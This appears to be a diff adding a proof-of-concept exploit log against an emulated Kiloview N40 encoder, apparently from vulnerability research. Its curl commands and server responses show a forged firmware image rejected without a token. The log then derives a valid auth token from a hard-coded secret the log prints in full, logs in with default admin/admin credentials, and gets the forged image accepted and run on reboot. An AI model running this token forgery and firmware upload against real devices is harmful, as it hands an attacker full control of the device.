@@ -1,0 +1,43 @@
+# emulated Kiloview N40 at http://127.0.0.1:45169 (QEMU host forward -> guest port 80); target file: _work/_v3_out/forged/c_forged.bin
+$ curl http://127.0.0.1:45169/api/v1/firmware/get
+   -> HTTP/1.1 200 OK  [Server: openresty/1.21.4.1]
+{"result":"ok"
+,
+"data":
+{"softwareVersion":"3.10.0012.0315","hardwareVersion":"1.1","ndiVersion":"v5","firmwareVersion":"2015.4"}
+}
+
+## 1. upload the forged image WITHOUT any token
+$ curl -X POST -F 'file=@_work/_v3_out/forged/c_forged.bin;type=application/octet-stream' http://127.0.0.1:45169/api/v1/firmware/upgrade
+   -> HTTP/1.1 200 OK  [Server: openresty/1.21.4.1]
+{"result":"error","msg":"Invalid token"}
+
+## 2. hard-coded API token: Klnk-Auth-Token = md5(device serial + 'vVYra34TX91jCT4Hknh1ttGuXvuDI25G' + Klnk-Auth-Nonce)
+$ printf '%s%s%s' 'EMU-N40-000001' 'vVYra34TX91jCT4Hknh1ttGuXvuDI25G' 'b06-11-poc' | md5sum
+3783d3ff98e8156e340d4bf587e4c9d8
+$ curl http://127.0.0.1:45169/api/v1/users/get            # no token (control)
+   -> HTTP/1.1 200 OK  [Server: openresty/1.21.4.1]
+{"result":"error","msg":"Invalid token"}
+
+$ curl -H 'Klnk-Auth-Nonce: b06-11-poc' -H 'Klnk-Auth-Token: 3783d3ff98e8156e340d4bf587e4c9d8' http://127.0.0.1:45169/api/v1/users/get
+   -> HTTP/1.1 200 OK  [Server: openresty/1.21.4.1]
+{"result":"ok"
+}
+
+## 3. factory default credentials admin / admin
+$ curl -X POST -d 'user=admin&password=admin' http://127.0.0.1:45169/api/v1/users/login
+   -> HTTP/1.1 200 OK  [Server: openresty/1.21.4.1]
+{"result":"ok"
+,
+"data":
+{"session":"","token":"9f7f7b83a7851eacf68fabdc9aaa9fb9","alias":"Admin","software":0}
+}
+
+## 4. upload the forged image with the hard-coded token (no credentials at all)
+$ curl -X POST -F 'file=@_work/_v3_out/forged/c_forged.bin;type=application/octet-stream' -H 'Klnk-Auth-Nonce: b06-11-poc' -H 'Klnk-Auth-Token: 3783d3ff98e8156e340d4bf587e4c9d8' http://127.0.0.1:45169/api/v1/firmware/upgrade
+   -> HTTP/1.1 200 OK  [Server: openresty/1.21.4.1]
+{"result":"ok"
+}
+
+## result: accepted -> the device reboots itself (proxy.Reboot(2), api_firmware.lua:240); on the next boot the
+## vendor initramfs runs process-firmware on the uploaded file (poc/e2e_update_boot_console.log)
